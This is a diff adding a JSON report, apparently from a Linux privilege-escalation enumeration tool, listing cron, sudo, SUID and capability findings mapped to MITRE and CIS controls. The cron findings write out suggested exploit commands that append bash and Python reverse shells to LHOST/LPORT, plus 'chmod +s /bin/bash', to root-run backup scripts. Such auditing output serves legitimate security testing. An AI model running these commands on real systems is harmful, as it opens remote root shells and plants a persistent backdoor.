@@ -1,0 +1,126 @@
+{
+  "os": "linux",
+  "total": 6,
+  "findings": [
+    {
+      "type": "capabilities",
+      "severity": "HIGH",
+      "binary": "ping",
+      "full_path": "/usr/bin/ping",
+      "caps": "cap_net_raw+ep",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "conditional",
+      "effect": "open raw sockets (packet sniffing; low direct privesc value)",
+      "mitre_attack": "T1548 - Abuse Elevation Control Mechanism",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "writable_cron",
+      "severity": "HIGH",
+      "script": "/usr/local/sbin/dev_backup.sh",
+      "schedule": "(cron PATH)",
+      "run_as": "indirect",
+      "commands": [
+        "echo 'bash -i >& /dev/tcp/LHOST/LPORT 0>&1' >> /usr/local/sbin/dev_backup.sh",
+        "echo 'python3 -c \\'import socket,subprocess,os;s=socket.socket();s.connect((\"LHOST\",LPORT));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])\\'' >> /usr/local/sbin/dev_backup.sh",
+        "echo 'chmod +s /bin/bash' >> /usr/local/sbin/dev_backup.sh"
+      ],
+      "primary_command": [
+        "echo 'bash -i >& /dev/tcp/LHOST/LPORT 0>&1' >> /usr/local/sbin/dev_backup.sh"
+      ],
+      "other_commands": [
+        "echo 'python3 -c \\'import socket,subprocess,os;s=socket.socket();s.connect((\"LHOST\",LPORT));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])\\'' >> /usr/local/sbin/dev_backup.sh",
+        "echo 'chmod +s /bin/bash' >> /usr/local/sbin/dev_backup.sh"
+      ],
+      "certainty": "conditional",
+      "mitre_attack": "T1053.003 - Cron",
+      "cis_control": "CIS Control 4.1 - Establish and Maintain a Secure Configuration Process"
+    },
+    {
+      "type": "cron",
+      "severity": "HIGH",
+      "script": "/usr/local/bin/main_backup.sh",
+      "schedule": "* * * * *",
+      "run_as": "root",
+      "commands": [
+        "echo 'bash -i >& /dev/tcp/LHOST/LPORT 0>&1' >> /usr/local/bin/main_backup.sh",
+        "echo 'python3 -c \\'import socket,subprocess,os;s=socket.socket();s.connect((\"LHOST\",LPORT));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])\\'' >> /usr/local/bin/main_backup.sh",
+        "echo 'chmod +s /bin/bash' >> /usr/local/bin/main_backup.sh"
+      ],
+      "primary_command": [
+        "echo 'bash -i >& /dev/tcp/LHOST/LPORT 0>&1' >> /usr/local/bin/main_backup.sh"
+      ],
+      "other_commands": [
+        "echo 'python3 -c \\'import socket,subprocess,os;s=socket.socket();s.connect((\"LHOST\",LPORT));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])\\'' >> /usr/local/bin/main_backup.sh",
+        "echo 'chmod +s /bin/bash' >> /usr/local/bin/main_backup.sh"
+      ],
+      "certainty": "conditional",
+      "mitre_attack": "T1053.003 - Cron",
+      "cis_control": "CIS Control 4.1 - Establish and Maintain a Secure Configuration Process"
+    },
+    {
+      "type": "sudo",
+      "severity": "CRITICAL",
+      "binary": "awk",
+      "full_path": "/usr/bin/awk",
+      "nopasswd": true,
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.003 - Sudo and Sudo Caching",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "newgrp",
+      "full_path": "/usr/bin/newgrp",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "su",
+      "full_path": "/usr/bin/su",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    }
+  ],
+  "schema_version": 2,
+  "tool_version": "1.0.0",
+  "coverage": {
+    "sections_parsed": 9,
+    "modules_total": 30,
+    "modules_matched": 21,
+    "modules_without_section": [
+      "doas",
+      "shadow_readable",
+      "nfs",
+      "logrotate",
+      "mysql_udf",
+      "docker_sock",
+      "credentials",
+      "service_binary",
+      "ssh_keys"
+    ],
+    "truncated_suspicion": false
+  },
+  "gtfobins": {
+    "source": "",
+    "snapshot_date": "",
+    "entries": 426,
+    "notes": ""
+  }
+}
